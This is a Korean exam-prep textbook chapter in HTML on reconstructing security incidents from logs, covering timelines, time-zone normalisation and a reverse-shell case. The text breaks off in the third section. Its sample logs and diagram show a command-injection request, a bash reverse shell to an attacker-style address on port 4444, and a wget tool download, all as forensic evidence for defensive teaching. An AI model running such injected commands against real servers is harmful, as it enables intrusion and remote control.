@@ -1,0 +1,1319 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>침해사고 유형별 시나리오 — 정보보안기사 실기편</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+
+<p class="book-head">실기편 · PART 4 침해사고 분석 및 대응 · K18</p>
+<h1>침해사고 유형별 시나리오</h1>
+<p class="lead">실기 시험의 침해사고(Security Incident) 문제는 사건 하나를 통째로 보여 주지 않는다. 웹 접근 로그(Access Log) 몇 줄, 프로세스 목록, 방화벽(Firewall) 로그, 프록시(Proxy) 로그, 이벤트 기록 같은 조각을 주고 "어떤 공격인가, 근거는 어느 줄인가, 어떻게 들어왔고 무엇을 남겼나, 어떻게 대응하나"를 묻는다. 이 장은 리버스 셸(Reverse Shell), 루트킷(Rootkit), 드라이브 바이 다운로드(Drive-by Download), 워터링 홀(Watering Hole), 악성코드(Malware) 행위 분석의 다섯 시나리오를 따라가며 그 조각을 시간순으로 엮어 원인과 대응을 끌어내는 법을 훈련한다. 침해사고 대응 절차와 디지털 포렌식(Digital Forensics) 원칙은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html#s9">필기 SECTION 28</a>, 악성코드와 웹을 통한 감염의 원리는 <a href="../../pilgi/vol2-concepts/s13-client-security-concept.html#s12">필기 SECTION 13</a>, 로그 파일 형식은 <a href="../../pilgi/vol2-concepts/s17-logs-audit-tools-concept.html#s11">필기 SECTION 17</a>에 있으므로 여기서는 한두 문장으로만 되짚는다. 백도어(Backdoor)·루트킷의 개별 점검 명령은 <a href="k03-system-hacking.html#s7">K03</a>, 점검 도구는 <a href="k17-check-tools.html">K17</a>, 웹 접근 로그 형식은 <a href="k12-web-server-sec.html#s8">K12</a>, 윈도우 초동 점검 명령은 <a href="k01-windows-ops.html#s12">K01</a>에서 다뤘다. 이 장은 그것들을 한 사건으로 묶는 데 분량을 쓴다. 공격 도구의 사용법이나 공격 코드 작성은 다루지 않는다. 로그에 남은 공격 문자열은 증거로 읽는 데 필요한 만큼만 보인다.</p>
+
+<nav class="toc">
+<strong>이 장의 순서</strong>
+<ol>
+<li><a href="#s1">침해사고 시나리오 분석의 틀</a></li>
+<li><a href="#s2">타임라인 만들기: 시각을 하나로 맞춘다</a></li>
+<li><a href="#s3">시나리오 ① 리버스 셸</a></li>
+<li><a href="#s4">시나리오 ② 루트킷</a></li>
+<li><a href="#s5">시나리오 ③ 드라이브 바이 다운로드</a></li>
+<li><a href="#s6">시나리오 ④ 워터링 홀</a></li>
+<li><a href="#s7">시나리오 ⑤ 악성코드 행위 분석</a></li>
+<li><a href="#s8">범위 확인·근절·복구와 보고</a></li>
+<li><a href="#s9">한눈에 정리</a></li>
+</ol>
+</nav>
+
+<!-- ====================================================== 1 -->
+<h2 id="s1">1. 침해사고 시나리오 분석의 틀</h2>
+
+<p>침해사고 시나리오를 분석한다는 것은 서로 다른 출처의 로그·명령 출력·파일 흔적을 시간순으로 엮어 공격자가 ① 어디로 들어와 ② 무엇을 실행하고 ③ 어떻게 머물렀으며 ④ 무엇을 하려 했는지 재구성하고, 그로부터 원인과 대응을 끌어내는 일이다. 증거 하나는 사건의 한 순간만 보여 준다. 웹 로그는 요청을, 프로세스 목록은 지금 도는 것을, 방화벽 로그는 오간 연결을 보여 줄 뿐이다. 이것들이 같은 시각, 같은 주소, 같은 프로세스로 이어질 때 비로소 "사건"이 된다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" xmlns="http://www.w3.org/2000/svg"><title>침해사고 분석에서 쓰는 세 갈래 증거와 병합</title><defs><marker id="k18m1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="10" width="225" height="150" rx="8" class="bx-plain"/><text x="122" y="36" class="t-c t-b">네트워크 증거</text>
+<text x="122" y="62" class="t-c t-sk">방화벽 허용·차단 로그</text>
+<text x="122" y="86" class="t-c t-sk">프록시 로그(URL·크기·형식)</text>
+<text x="122" y="110" class="t-c t-sk">DNS 질의 로그</text>
+<text x="122" y="134" class="t-c t-sk">IDS·IPS 경보</text>
+<rect x="247" y="10" width="225" height="150" rx="8" class="bx-plain"/><text x="360" y="36" class="t-c t-b">호스트 증거</text>
+<text x="360" y="62" class="t-c t-sk">프로세스 트리·네트워크 연결</text>
+<text x="360" y="86" class="t-c t-sk">인증·계정 로그</text>
+<text x="360" y="110" class="t-c t-sk">감사 로그(auditd·Sysmon)</text>
+<text x="360" y="134" class="t-c t-sk">파일 시각·지속성 위치</text>
+<rect x="484" y="10" width="226" height="150" rx="8" class="bx-plain"/><text x="597" y="36" class="t-c t-b">애플리케이션 증거</text>
+<text x="597" y="62" class="t-c t-sk">웹 접근·오류 로그</text>
+<text x="597" y="86" class="t-c t-sk">FTP 전송 로그</text>
+<text x="597" y="110" class="t-c t-sk">DB·메일 서버 로그</text>
+<text x="597" y="134" class="t-c t-sk">응용의 감사 기록</text>
+<path d="M122 160 L300 192" class="ln" marker-end="url(#k18m1)"/>
+<path d="M360 160 L360 192" class="ln" marker-end="url(#k18m1)"/>
+<path d="M597 160 L420 192" class="ln" marker-end="url(#k18m1)"/>
+<rect x="200" y="194" width="320" height="40" rx="6" class="bx-key"/><text x="360" y="219" class="t-c t-b">시각 정규화 → 하나의 타임라인</text>
+<path d="M360 234 L360 252" class="ln" marker-end="url(#k18m1)"/>
+<rect x="150" y="254" width="420" height="40" rx="6" class="bx-proc"/><text x="360" y="279" class="t-c t-b">공격 단계 재구성 → 원인 · 영향 · 대응</text>
+</svg>
+<figcaption><b>그림 K18-1</b> 이 장의 지도. 세 갈래 증거를 시각으로 맞춰 한 줄로 세우고(2절), 그 줄에서 공격 단계를 읽어 낸다(3~7절). 마지막에 같은 지표로 다른 시스템을 뒤져 범위를 정한다(8절).</figcaption>
+</figure>
+
+<h3>공격 단계와 단계마다 남는 흔적</h3>
+
+<p>공격 단계를 나누는 틀은 여럿이지만 실기 답안에는 그림 K18-2의 일곱 단계 정도로 나누면 충분하다. 권한 상승(Privilege Escalation)은 일반 사용자나 서비스 계정의 권한에서 관리자 권한을 얻어 내는 것이고, 지속성(Persistence)은 재부팅이나 프로세스 종료 뒤에도 공격자가 다시 접근하거나 악성코드가 다시 실행되게 하는 장치이고, C&amp;C(Command and Control, 명령·제어)는 감염된 시스템이 공격자의 지시를 받고 결과를 보내는 통신이다. 내부 이동(Lateral Movement)은 처음 장악한 시스템을 발판으로 같은 망의 다른 시스템으로 옮겨 가는 행위다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 210" role="img" xmlns="http://www.w3.org/2000/svg"><title>공격 단계와 단계별 대표 흔적</title><defs><marker id="k18m2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="10" y="22" class="t-b">공격자의 단계</text>
+<rect x="8" y="36" width="92" height="44" rx="6" class="bx-cipher"/><text x="54" y="63" class="t-c t-b">초기 침투</text>
+<rect x="109" y="36" width="92" height="44" rx="6" class="bx-cipher"/><text x="155" y="63" class="t-c t-b">실행</text>
+<rect x="210" y="36" width="92" height="44" rx="6" class="bx-cipher"/><text x="256" y="63" class="t-c t-b">지속성</text>
+<rect x="311" y="36" width="92" height="44" rx="6" class="bx-cipher"/><text x="357" y="63" class="t-c t-b">권한 상승</text>
+<rect x="412" y="36" width="92" height="44" rx="6" class="bx-cipher"/><text x="458" y="63" class="t-c t-b">은폐</text>
+<rect x="513" y="36" width="92" height="44" rx="6" class="bx-cipher"/><text x="559" y="63" class="t-c t-b">C&amp;C·이동</text>
+<rect x="614" y="36" width="98" height="44" rx="6" class="bx-cipher"/><text x="663" y="63" class="t-c t-b">목적 달성</text>
+<path d="M100 58 L109 58" class="ln" marker-end="url(#k18m2)"/>
+<path d="M201 58 L210 58" class="ln" marker-end="url(#k18m2)"/>
+<path d="M302 58 L311 58" class="ln" marker-end="url(#k18m2)"/>
+<path d="M403 58 L412 58" class="ln" marker-end="url(#k18m2)"/>
+<path d="M504 58 L513 58" class="ln" marker-end="url(#k18m2)"/>
+<path d="M605 58 L614 58" class="ln" marker-end="url(#k18m2)"/>
+<rect x="8" y="92" width="704" height="80" rx="6" class="bx-note"/>
+<text x="54" y="114" class="t-c t-sk">웹 요청 로그</text><text x="54" y="136" class="t-c t-sk">메일 첨부</text><text x="54" y="158" class="t-c t-sk">4625→4624</text>
+<text x="155" y="114" class="t-c t-sk">웹 서버→셸</text><text x="155" y="136" class="t-c t-sk">4688·Sysmon 1</text><text x="155" y="158" class="t-c t-sk">auditd execve</text>
+<text x="256" y="114" class="t-c t-sk">cron·서비스</text><text x="256" y="136" class="t-c t-sk">Run 키</text><text x="256" y="158" class="t-c t-sk">SSH 공개키</text>
+<text x="357" y="114" class="t-c t-sk">sudo·su 기록</text><text x="357" y="136" class="t-c t-sk">SetUID 파일</text><text x="357" y="158" class="t-c t-sk">커널 결함 악용</text>
+<text x="458" y="114" class="t-c t-sk">로그 삭제</text><text x="458" y="136" class="t-c t-sk">시각 조작</text><text x="458" y="158" class="t-c t-sk">루트킷</text>
+<text x="559" y="114" class="t-c t-sk">주기적 연결</text><text x="559" y="136" class="t-c t-sk">DNS 질의</text><text x="559" y="158" class="t-c t-sk">내부 SMB·RDP</text>
+<text x="663" y="114" class="t-c t-sk">대량 전송</text><text x="663" y="136" class="t-c t-sk">파일 암호화</text><text x="663" y="158" class="t-c t-sk">서비스 장애</text>
+<text x="360" y="198" class="t-c t-s">한 단계의 흔적만으로 결론 내리지 않는다. 앞뒤 단계의 흔적이 시각·주소·프로세스로 이어지는지 본다.</text>
+</svg>
+<figcaption><b>그림 K18-2</b> 공격 단계와 단계마다 남는 대표 흔적(단순화). 숫자는 윈도우 보안 로그와 Sysmon의 이벤트 ID다. 모든 사고가 모든 단계를 거치지는 않으며 순서가 바뀌기도 한다.</figcaption>
+</figure>
+
+<div class="deep"><strong>심화 — 공격 단계를 나누는 틀</strong>
+<p>사이버 킬 체인(Cyber Kill Chain)은 침입을 정찰, 무기화, 전달, 익스플로잇(Exploit), 설치, 명령·제어, 목적 달성의 일곱 단계로 나누고 "앞 단계 하나만 끊어도 공격이 멈춘다"는 방어 관점을 준다. 다만 침입 이후의 행동(권한 상승, 은폐, 내부 이동)은 "설치"와 "명령·제어" 안에 뭉뚱그려져 있다. 그래서 사고 분석 현장에서는 침입 후 행동을 전술(Tactic, 공격자가 이루려는 목표)과 기법(Technique, 그 목표를 이루는 방법)의 행렬로 잘게 나눈 MITRE ATT&amp;CK 같은 분류를 함께 쓴다. 그림 K18-2는 두 틀을 섞어 실기 답안에 쓰기 좋게 줄인 것이다. 어느 틀을 쓰든 답안에서 중요한 것은 이름이 아니라 "이 흔적이 이 단계의 근거다"라는 연결이다.</p>
+</div>
+
+<h3>시나리오별 첫 단서와 결정적 근거</h3>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>시나리오</th><th>흔한 첫 단서</th><th>결정적 근거</th><th>1차 대응</th><th>절</th></tr></thead>
+<tbody>
+<tr><td>리버스 셸</td><td>웹 서버에서 외부 고위 포트로 나가는 연결 경보</td><td>웹 서버 프로세스의 자식으로 셸이 돌고, 그 셸의 입출력이 외부 소켓에 연결됨</td><td>연결 차단·프로세스 격리, 침투 취약점(Vulnerability) 수정, 아웃바운드 허용 목록(Allowlist)</td><td>3</td></tr>
+<tr><td>루트킷</td><td>외부 장비에는 보이는 연결·포트가 서버 안 명령에는 안 보임</td><td>신뢰 도구·외부 관찰과 시스템 도구의 결과 차이, 변조된 바이너리·선적재 라이브러리·숨은 모듈</td><td>증거 확보 뒤 재설치, 모든 비밀값 교체</td><td>4</td></tr>
+<tr><td>드라이브 바이 다운로드</td><td>사용자 PC의 백신·EDR(Endpoint Detection and Response) 경보, 프록시의 실행 파일 내려받기</td><td>정상 사이트 방문 직후 사용자 조작 없이 이어진 리다이렉트 → 공격 코드 → 실행 파일 요청</td><td>PC 격리, 유포지·C&amp;C 차단, 브라우저·플러그인 패치</td><td>5</td></tr>
+<tr><td>워터링 홀</td><td>같은 부서 여러 PC가 같은 외부 사이트 방문 뒤 감염</td><td>표적 조직이 자주 가는 사이트의 변조 + 표적 IP에만 공격 코드가 전달됨</td><td>사이트 운영자 통보, 유포지 차단, 감염 PC 범위 확인</td><td>6</td></tr>
+<tr><td>악성코드 행위 분석</td><td>확보한 의심 파일</td><td>격리 환경에서 관찰한 파일·레지스트리(Registry)·프로세스·네트워크 변화</td><td>침해 지표(IoC, Indicator of Compromise) 추출과 전사 검색, 탐지 규칙 등록</td><td>7</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="tip"><strong>답안 쓰는 법 — 시나리오 서술형 다섯 줄 골격</strong>
+<ul>
+<li>① <strong>유형</strong>: "웹 명령 삽입(OS Command Injection)으로 시작된 리버스 셸 침해다."</li>
+<li>② <strong>근거</strong>: 로그의 줄과 값을 짚는다. "03:44:09 요청의 host 인자에 /dev/tcp/203.0.113.7/4444가 있고, 1초 뒤 방화벽 로그에 UID 33(www-data)의 4444번 아웃바운드 연결이 있다."</li>
+<li>③ <strong>경로·원인</strong>: "ping.php가 입력을 검증하지 않고 셸에 넘긴다."</li>
+<li>④ <strong>영향</strong>: "www-data 권한으로 명령 실행, /tmp에 악성 파일 설치, cron 지속성 등록. root 획득 흔적은 없다."</li>
+<li>⑤ <strong>대응</strong>: 격리 → 근절 → 복구 → 재발 방지 순으로 하나씩. "근절"에 원인 취약점 수정이, "재발 방지"에 탐지·통제 보강이 들어가야 점수가 온다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>"흔적이 없다"는 "침해가 없다"가 아니다. 로그가 꺼져 있었거나, 지워졌거나(로그가 텅 빈 것 자체가 단서), 루트킷이 감췄을 수 있다.</li>
+<li>대응에 "악성 파일 삭제"만 쓰면 감점된다. 들어온 길(취약점·탈취 계정)을 막지 않으면 같은 공격자가 다시 들어온다.</li>
+<li>드라이브 바이 다운로드와 워터링 홀은 같은 사건에 함께 붙는 이름이다. 감염 방식(방문만으로 감염)과 표적 선택 방식(표적이 찾아오는 곳을 노림)을 구분해 쓴다(5·6절).</li>
+</ul>
+</div>
+
+<!-- ====================================================== 2 -->
+<h2 id="s2">2. 타임라인 만들기: 시각을 하나로 맞춘다</h2>
+
+<p>타임라인 분석(Timeline Analysis)은 여러 출처의 시각을 하나의 기준 시간대로 바꿔 한 줄로 정렬하고, 그 순서에서 사건의 인과를 재구성하는 기법이다. 원리와 파일의 MAC 시각(MAC Time)은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html#s14">필기 SECTION 28의 14절</a>에 있다. 실기에서 자주 막히는 곳은 원리가 아니라 <strong>시각 표기가 로그마다 다르다</strong>는 점이다. 아래는 3절에서 분석할 사고에서 뽑은 네 줄이다. 모두 같은 서버(web01, 10.0.0.15)에 관한 기록이다.</p>
+
+<pre><code>① 웹 접근 로그 /var/log/apache2/access.log (Combined 형식)
+203.0.113.7 - - [08/Dec/2026:03:41:02 +0900] "GET /tools/ping.php?host=127.0.0.1%3Bid HTTP/1.1" 200 466 "-" "curl/8.5.0"
+
+② 감사 로그 /var/log/audit/audit.log (auditd)
+type=SYSCALL msg=audit(1796668862.517:4021): arch=c000003e syscall=59 success=yes exit=0 ... ppid=1822 pid=5090 auid=4294967295 uid=33 ... comm="sh" exe="/usr/bin/dash" key="web_exec"
+
+③ 커널 로그 /var/log/kern.log (iptables LOG, 전통 syslog 형식)
+Dec  8 03:44:10 web01 kernel: [81234.567890] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=203.0.113.7 ... PROTO=TCP SPT=45122 DPT=4444 ... SYN URGP=0 UID=33 GID=33
+
+④ 관제 시스템(SIEM)으로 내보낸 EDR 경보 (UTC)
+2026-12-07T19:05:12Z host=web01 rule="Shell with outbound network connection" process=bash pid=5104 dst=203.0.113.7:4444</code></pre>
+
+<figure class="fig">
+<svg viewBox="0 0 720 270" role="img" xmlns="http://www.w3.org/2000/svg"><title>로그마다 다른 시각 표기를 한국 표준시로 맞추는 과정</title><defs><marker id="k18m3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="160" y="18" class="t-c t-b">원본 시각 표기</text><text x="425" y="18" class="t-c t-b">변환 규칙</text><text x="615" y="18" class="t-c t-b">기준 시각(KST)</text>
+<rect x="10" y="30" width="300" height="50" rx="6" class="bx-plain"/><text x="20" y="48" class="t-s">① 웹 접근 로그</text><text x="20" y="70" class="t-m">[08/Dec/2026:03:41:02 +0900]</text>
+<rect x="340" y="36" width="170" height="38" rx="6" class="bx-proc"/><text x="425" y="60" class="t-c t-sk">오프셋 +0900 확인</text>
+<rect x="530" y="36" width="180" height="38" rx="6" class="bx-key"/><text x="620" y="60" class="t-c t-m">12-08 03:41:02</text>
+<rect x="10" y="90" width="300" height="50" rx="6" class="bx-plain"/><text x="20" y="108" class="t-s">② auditd</text><text x="20" y="130" class="t-m">audit(1796668862.517:4021)</text>
+<rect x="340" y="96" width="170" height="38" rx="6" class="bx-proc"/><text x="425" y="120" class="t-c t-sk">에포크 초 → UTC → +9h</text>
+<rect x="530" y="96" width="180" height="38" rx="6" class="bx-key"/><text x="620" y="120" class="t-c t-m">12-08 03:41:02</text>
+<rect x="10" y="150" width="300" height="50" rx="6" class="bx-plain"/><text x="20" y="168" class="t-s">③ 커널 로그(syslog)</text><text x="20" y="190" class="t-m">Dec  8 03:44:10</text>
+<rect x="340" y="156" width="170" height="38" rx="6" class="bx-proc"/><text x="425" y="180" class="t-c t-sk">연도·시간대 보완</text>
+<rect x="530" y="156" width="180" height="38" rx="6" class="bx-key"/><text x="620" y="180" class="t-c t-m">12-08 03:44:10</text>
+<rect x="10" y="210" width="300" height="50" rx="6" class="bx-plain"/><text x="20" y="228" class="t-s">④ SIEM 경보</text><text x="20" y="250" class="t-m">2026-12-07T19:05:12Z</text>
+<rect x="340" y="216" width="170" height="38" rx="6" class="bx-proc"/><text x="425" y="240" class="t-c t-sk">Z = UTC → +9h</text>
+<rect x="530" y="216" width="180" height="38" rx="6" class="bx-key"/><text x="620" y="240" class="t-c t-m">12-08 04:05:12</text>
+<path d="M310 55 L340 55" class="ln" marker-end="url(#k18m3)"/><path d="M510 55 L530 55" class="ln" marker-end="url(#k18m3)"/>
+<path d="M310 115 L340 115" class="ln" marker-end="url(#k18m3)"/><path d="M510 115 L530 115" class="ln" marker-end="url(#k18m3)"/>
+<path d="M310 175 L340 175" class="ln" marker-end="url(#k18m3)"/><path d="M510 175 L530 175" class="ln" marker-end="url(#k18m3)"/>
+<path d="M310 235 L340 235" class="ln" marker-end="url(#k18m3)"/><path d="M510 235 L530 235" class="ln" marker-end="url(#k18m3)"/>
+</svg>
+<figcaption><b>그림 K18-3</b> 네 가지 시각 표기를 한국 표준시(KST, UTC+9)로 맞춘다. ④는 날짜가 12월 7일로 찍혀 있지만 UTC이므로 KST로는 12월 8일 04:05:12다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>출처</th><th>표기의 특징</th><th>맞추는 법</th></tr></thead>
+<tbody>
+<tr><td>웹 접근 로그 <code>%t</code></td><td>HTTP(HyperText Transfer Protocol) 요청을 받은 시각, 끝에 시간대 오프셋(+0900)이 붙는다</td><td>오프셋을 확인하고 그대로 쓴다. 서버가 UTC로 설정돼 있으면 +0000으로 찍힌다</td></tr>
+<tr><td>auditd <code>audit(초.밀리초:일련번호)</code></td><td>1970-01-01 00:00:00 UTC부터 센 초(유닉스 시각, Epoch Time). 콜론 뒤는 이벤트 일련번호로, 같은 번호의 줄은 한 사건이다</td><td><code>ausearch -i</code>로 지역 시각으로 풀거나 <code>date -d @초</code>로 변환</td></tr>
+<tr><td>전통 syslog</td><td>"월 일 시:분:초"만 있고 <strong>연도와 시간대가 없다</strong></td><td>파일 수정 연도, 로그 순환(Log Rotation) 시점, 서버 시간대 설정으로 보완. 최근 rsyslog는 설정에 따라 연도와 오프셋이 들어간 형식으로도 쓴다</td></tr>
+<tr><td>SIEM(Security Information and Event Management)·EDR·Sysmon</td><td>대개 UTC. 끝의 <code>Z</code>(Zulu)가 UTC 표시다</td><td>+9시간. 날짜가 바뀌는 경계(UTC 15시 이후)에 주의</td></tr>
+<tr><td>윈도우 이벤트 로그</td><td>파일 안에는 UTC로 저장되고, 이벤트 뷰어는 보는 PC의 시간대로 바꿔 보여 준다</td><td>다른 시간대의 PC에서 연 화면 캡처끼리 비교할 때 주의</td></tr>
+</tbody>
+</table>
+</div>
+
+<pre><code>$ TZ=Asia/Seoul date -d @1796668862 '+%F %T %z'
+2026-12-08 03:41:02 +0900
+$ date -u -d @1796668862 '+%F %T %z'
+2026-12-07 18:41:02 +0000</code></pre>
+
+<ul>
+<li>1행: <code>-d @초</code>는 유닉스 시각을 날짜로 바꾼다. <code>TZ=Asia/Seoul</code>로 시간대를 정해 출력한다. <code>%F</code>는 연-월-일, <code>%T</code>는 시:분:초, <code>%z</code>는 오프셋.</li>
+<li>3행: <code>-u</code>는 UTC로 출력한다. 같은 순간이 UTC로는 전날 18:41:02다. ②와 ①이 같은 초에 찍혔다는 것은 "웹 요청이 들어온 그 순간 www-data(UID 33) 권한의 sh가 실행됐다"는 뜻이다.</li>
+</ul>
+
+<h3>합친 타임라인</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 360" role="img" xmlns="http://www.w3.org/2000/svg"><title>web01 사고의 병합 타임라인</title><defs></defs>
+<path d="M130 24 L130 340" class="ln-thin"/>
+<text x="10" y="18" class="t-s">KST 12-08</text>
+<circle cx="130" cy="44" r="6" class="bx-plain"/><text x="115" y="49" class="t-e t-m">03:38:55</text>
+<rect x="150" y="30" width="58" height="26" rx="4" class="bx-plain"/><text x="179" y="48" class="t-c t-s">웹</text><text x="220" y="48">경로 탐색 요청 수십 건(404) — 정찰</text>
+<circle cx="130" cy="94" r="6" class="bx-cipher"/><text x="115" y="99" class="t-e t-m">03:41:02</text>
+<rect x="150" y="80" width="58" height="26" rx="4" class="bx-plain"/><text x="179" y="98" class="t-c t-s">웹+감사</text><text x="220" y="98">host 인자에 ;id → 같은 초에 sh 실행(UID 33)</text>
+<circle cx="130" cy="144" r="6" class="bx-cipher"/><text x="115" y="149" class="t-e t-m">03:44:09</text>
+<rect x="150" y="130" width="58" height="26" rx="4" class="bx-plain"/><text x="179" y="148" class="t-c t-s">웹</text><text x="220" y="148">host 인자에 /dev/tcp/203.0.113.7/4444 — 셸 연결 명령</text>
+<circle cx="130" cy="194" r="6" class="bx-cipher"/><text x="115" y="199" class="t-e t-m">03:44:10</text>
+<rect x="150" y="180" width="58" height="26" rx="4" class="bx-plain"/><text x="179" y="198" class="t-c t-s">커널</text><text x="220" y="198">UID 33이 203.0.113.7:4444로 SYN — 리버스 셸 성립</text>
+<circle cx="130" cy="244" r="6" class="bx-cipher"/><text x="115" y="249" class="t-e t-m">03:47:31</text>
+<rect x="150" y="230" width="58" height="26" rx="4" class="bx-plain"/><text x="179" y="248" class="t-c t-s">감사</text><text x="220" y="248">wget으로 /tmp/.x/upd 내려받기 — 도구 반입</text>
+<circle cx="130" cy="294" r="6" class="bx-cipher"/><text x="115" y="299" class="t-e t-m">03:49:12</text>
+<rect x="150" y="280" width="58" height="26" rx="4" class="bx-plain"/><text x="179" y="298" class="t-c t-s">감사</text><text x="220" y="298">crontab 실행 — www-data의 cron 지속성 등록</text>
+<circle cx="130" cy="334" r="6" class="bx-proc"/><text x="115" y="339" class="t-e t-m">04:05:12</text>
+<rect x="150" y="320" width="58" height="26" rx="4" class="bx-proc"/><text x="179" y="338" class="t-c t-s">SIEM</text><text x="220" y="338">EDR 경보로 탐지 — 성립 후 약 21분</text>
+</svg>
+<figcaption><b>그림 K18-4</b> 네 출처를 합친 타임라인. 정찰 → 명령 삽입 시험 → 리버스 셸 → 도구 반입 → 지속성 순서가 드러난다. 침입에서 탐지까지 걸린 시간을 체류 시간(Dwell Time)이라 한다.</figcaption>
+</figure>
+
+<div class="deep"><strong>심화 — 웹 로그의 시각은 "요청을 받은 때"다</strong>
+<p>Apache(Apache HTTP Server)의 <code>%t</code>는 요청을 받은 시각이지만, 로그 줄 자체는 응답이 끝난 뒤에 파일에 쓰인다. 리버스 셸을 띄운 요청은 셸 세션이 끝나거나 시간 제한에 걸릴 때까지 응답이 끝나지 않으므로, 03:44:09 줄은 몇십 분 뒤에야 파일에 나타날 수 있다. 그래서 파일에서 줄의 순서와 <code>%t</code>의 순서가 어긋나기도 한다. 타임라인은 파일의 줄 순서가 아니라 기록된 시각으로 정렬해야 한다. 처리 시간을 남기는 <code>%D</code>(마이크로초)나 <code>%T</code>(초)를 로그 형식에 넣어 두면 이런 요청이 "비정상적으로 오래 걸린 요청"으로 바로 드러난다.</p>
+</div>
+
+<div class="tip"><strong>답안 쓰는 법 — 시각 문제</strong>
+<ul>
+<li>지문의 로그 시각이 섞여 있으면 답안 첫 줄에 기준 시간대를 밝힌다: "모든 시각은 KST로 환산했다(SIEM은 UTC+9)."</li>
+<li>인과를 주장할 때는 같은 초, 같은 주소, 같은 PID처럼 <strong>두 개 이상의 공통값</strong>을 근거로 든다.</li>
+<li>사전 대책으로 "모든 서버·장비의 NTP(Network Time Protocol) 시각 동기화와 로그의 시간대 표기 통일"을 쓰면 준비 단계 점수가 된다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>UTC 경보를 KST로 착각해 "탐지가 침입보다 먼저"라는 모순된 타임라인을 쓴다. Z, +0000, UtcTime 같은 표시를 먼저 찾는다.</li>
+<li>auditd의 <code>audit(1796668862.517:4021)</code>에서 콜론 뒤 4021은 시각이 아니라 이벤트 일련번호다.</li>
+<li>시스템 시계가 틀어져 있으면 변환을 정확히 해도 어긋난다. 수집할 때 "시스템 시각과 실제 시각의 차이"를 함께 기록해 두는 이유다.</li>
+</ul>
+</div>
+
+
+<!-- ====================================================== 3 -->
+<h2 id="s3">3. 시나리오 ① 리버스 셸</h2>
+
+<p>리버스 셸(Reverse Shell, 역방향 셸)은 침해된 시스템이 공격자가 기다리는 주소로 <strong>먼저 연결을 열고</strong>, 그 연결에 셸의 표준 입력·출력·오류를 붙여 공격자에게 넘겨주는 원격 제어 방식이다. 들어오는 연결을 막는 방화벽도 나가는 연결은 열어 두는 경우가 많다는 점을 노린다. 서버에 대기 포트를 여는 바인드 셸(Bind Shell)과의 연결 방향 차이, <code>ss</code>와 <code>/proc/PID/fd</code>로 셸의 소켓을 확인하는 법은 <a href="k03-system-hacking.html#s7">K03 7절</a>에서 다뤘다. 이 절은 리버스 셸이 <strong>어떻게 생겼는지</strong>를 웹 로그·감사 로그(Audit Log)·방화벽 로그로 거슬러 올라가 밝히는 데 집중한다.</p>
+
+<h3>상황</h3>
+
+<p>12월 8일 04:05 관제 시스템에 "외부로 연결된 셸 프로세스" 경보가 web01(10.0.0.15, Debian, Apache + PHP)에서 올라왔다. 담당자는 서버를 끄지 않고 신뢰할 수 있는 도구로 프로세스·연결을 수집한 뒤 아래 로그를 확보했다. 2절의 타임라인이 이 사고다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 400" role="img" xmlns="http://www.w3.org/2000/svg"><title>명령 삽입에서 리버스 셸까지의 메시지 순서</title><defs><marker id="k18m4" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m5" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker><marker id="k18m6" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-dash" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="10" width="140" height="40" rx="6" class="bx-cipher"/><text x="90" y="28" class="t-c t-b">공격자</text><text x="90" y="44" class="t-c t-s">203.0.113.7</text>
+<rect x="260" y="10" width="140" height="40" rx="6" class="bx-plain"/><text x="330" y="28" class="t-c t-b">Apache·PHP</text><text x="330" y="44" class="t-c t-s">web01, www-data</text>
+<rect x="430" y="10" width="140" height="40" rx="6" class="bx-plain"/><text x="500" y="28" class="t-c t-b">셸 프로세스</text><text x="500" y="44" class="t-c t-s">web01, www-data</text>
+<rect x="590" y="10" width="120" height="40" rx="6" class="bx-cipher"/><text x="650" y="28" class="t-c t-b">내려받기 서버</text><text x="650" y="44" class="t-c t-s">198.51.100.9</text>
+<path d="M90 50 L90 390" class="ln-thin"/><path d="M330 50 L330 390" class="ln-thin"/><path d="M500 50 L500 390" class="ln-thin"/><path d="M650 50 L650 390" class="ln-thin"/>
+<text x="96" y="74" class="t-s">① GET ping.php?host=127.0.0.1;id</text>
+<path d="M90 80 L328 80" class="ln" marker-end="url(#k18m4)"/>
+<text x="336" y="100" class="t-s">② sh -c "ping …;id"</text>
+<path d="M330 106 L498 106" class="ln" marker-end="url(#k18m4)"/>
+<text x="96" y="128" class="t-s">③ 200 응답에 uid=33(www-data)</text>
+<path d="M330 134 L92 134" class="ln-dash" marker-end="url(#k18m6)"/>
+<text x="96" y="162" class="t-sb">④ host=…;bash -c "…/dev/tcp/203.0.113.7/4444…"</text>
+<path d="M90 168 L328 168" class="ln-bad" marker-end="url(#k18m5)"/>
+<text x="336" y="190" class="t-s">⑤ sh → bash -i 생성</text>
